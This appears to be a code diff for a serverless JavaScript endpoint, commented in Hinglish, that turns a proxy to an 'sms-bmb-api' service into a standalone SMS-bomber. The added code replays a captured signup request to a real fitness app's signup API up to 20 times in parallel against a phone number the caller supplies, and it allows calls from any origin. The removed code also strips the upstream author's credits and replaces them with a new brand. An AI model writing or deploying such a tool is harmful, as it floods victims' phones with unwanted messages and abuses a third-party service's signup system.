@@ -1,61 +1,89 @@
-// File: api/index.js
-module.exports = async (req, res) => {
-  try {
-    const queryString = new URLSearchParams(req.query).toString();
-    const targetUrl = queryString 
-      ? `https://sms-bmb-api.fakcloud.tech/?${queryString}` 
-      : "https://sms-bmb-api.fakcloud.tech/";
-    
-    const fetchResponse = await fetch(targetUrl);
-    const rawData = await fetchResponse.text();
-    
-    let usefulData = rawData;
-    
-    try {
-        let jsonData = JSON.parse(rawData);
-        
-        // 1. Tumhari custom branding set ki
-        jsonData.Branding = "𐏓꯭Ξ⤹³𓆩˹𝐍𝐸𝑋𝐺𝐸𝑁-𝑇𝐸𝐶𝐻-𝑍𝑂𝑁𝐸꧊𓆪";
-        
-        // 2. Owner change kiya aur Website/WhatsApp remove kar diya
-        if (jsonData.Credits) {
-            jsonData.Credits.Owner = "NexGen Tech Zone";
-            delete jsonData.Credits.Website;
-            delete jsonData.Credits.WhatsApp;
-        }
-        
-        usefulData = JSON.stringify(jsonData, null, 2);
-    } catch (e) {
-        usefulData = rawData;
-    }
-
-    res.setHeader('Content-Type', 'text/html');
-    res.status(200).send(`
-      <html>
-        <head>
-          <title>NexGen Tech System</title>
-          <meta name="viewport" content="width=device-width, initial-scale=1.0">
-        </head>
-        <body style="background-color: black; color: #00FF00; font-family: monospace; text-align: center; padding-top: 8%;">
-          <h1>⚡ Developed By NexGen Tech ⚡</h1>
-          <p style="color: #aaaaaa;">[ System Core Active ]</p>
-          <hr style="border-color: #00FF00; width: 70%;">
-          
-          <div style="background: #111; padding: 20px; border: 1px dashed #00FF00; display: inline-block; text-align: left; max-width: 90%; overflow-x: auto; margin-top: 20px;">
-            <h3 style="margin-top: 0; color: white;">[ Output Response ]</h3>
-            <pre style="margin: 0; font-size: 16px;">${usefulData}</pre>
-          </div>
-        </body>
-      </html>
-    `);
-  } catch (error) {
-    res.setHeader('Content-Type', 'text/html');
-    res.status(500).send(`
-      <body style="background-color: black; color: red; font-family: monospace; text-align: center; padding-top: 10%;">
-        <h1>[!] API CONNECTION FAILED [!]</h1>
-        <h2>Developed By NexGen Tech</h2>
-        <p>Error Details: Target API connect nahi ho rahi.</p>
-      </body>
-    `);
-  }
+// ================= CONFIG — APNI CAPTURED REQUEST YAHAN PASTE KARO =================
+const CONFIG = {
+  url: "https://prod.fitflexapp.com/api/users/signupV1",
+  method: "POST",
+  // DevTools → Network → request → "Copy as cURL" se exact headers lo.
+  // Sirf wo headers rakho jo zaroori hain (Content-Type, User-Agent, Accept, koi auth/device id).
+  headers: {
+    "Content-Type": "application/json",
+    "Accept": "application/json",
+    "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0 Safari/537.36",
+    "Origin": "https://fitflexapp.com",
+    "Referer": "https://fitflexapp.com/",
+    // "x-device-id": "...",   // agar request me hai to YAHAN daalo
+    // "Cookie": "...",        // agar chahiye
+  },
+  // Body template — {phone} ko runtime par replace kiya jayega.
+  // Baqi fields (deviceId, countryCode, name, password...) wahi rakho jo request me thay.
+  bodyTemplate: {
+    phone: "{phone}",
+    // countryCode: "92",
+    // deviceId: "some-uuid",
+  },
 };
+// ==================================================================================
+
+const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
+
+async function sendOne(phone) {
+  const body = JSON.parse(
+    JSON.stringify(CONFIG.bodyTemplate).replaceAll("{phone}", phone)
+  );
+
+  const controller = new AbortController();
+  const t = setTimeout(() => controller.abort(), 8000); // per-request timeout
+
+  try {
+    const r = await fetch(CONFIG.url, {
+      method: CONFIG.method,
+      headers: CONFIG.headers,
+      body: CONFIG.method === "GET" ? undefined : JSON.stringify(body),
+      signal: controller.signal,
+    });
+    const text = await r.text();
+    return { ok: r.ok, status: r.status, snippet: text.slice(0, 120) };
+  } catch (e) {
+    return { ok: false, status: 0, error: e.name === "AbortError" ? "timeout" : String(e) };
+  } finally {
+    clearTimeout(t);
+  }
+}
+
+export default async function handler(req, res) {
+  // ---- CORS ----
+  res.setHeader("Access-Control-Allow-Origin", "*");
+  res.setHeader("Access-Control-Allow-Methods", "POST, OPTIONS");
+  res.setHeader("Access-Control-Allow-Headers", "Content-Type");
+  if (req.method === "OPTIONS") return res.status(204).end();
+  if (req.method !== "POST") return res.status(405).json({ error: "POST only" });
+
+  // ---- Input ----
+  let payload = req.body;
+  if (typeof payload === "string") {
+    try { payload = JSON.parse(payload); } catch { payload = {}; }
+  }
+  const phone = (payload?.phone || "").trim();
+  const count = Math.min(Math.max(parseInt(payload?.count ?? 1, 10) || 1, 1), 20);
+  const gap = Math.min(Math.max(parseInt(payload?.gap ?? 400, 10) || 400, 0), 3000);
+
+  if (!phone) return res.status(400).json({ error: "phone required" });
+
+  // ---- Fire (parallel chunks, timeout-safe) ----
+  const started = Date.now();
+  const results = [];
+  for (let i = 0; i < count; i += 5) {
+    const chunk = Array.from({ length: Math.min(5, count - i) }, () => sendOne(phone));
+    results.push(...(await Promise.all(chunk)));
+    if (i + 5 < count) await sleep(gap);
+  }
+
+  const ok = results.filter((r) => r.ok).length;
+  res.status(200).json({
+    phone,
+    requested: count,
+    success: ok,
+    failed: count - ok,
+    ms: Date.now() - started,
+    results,
+  });
+}
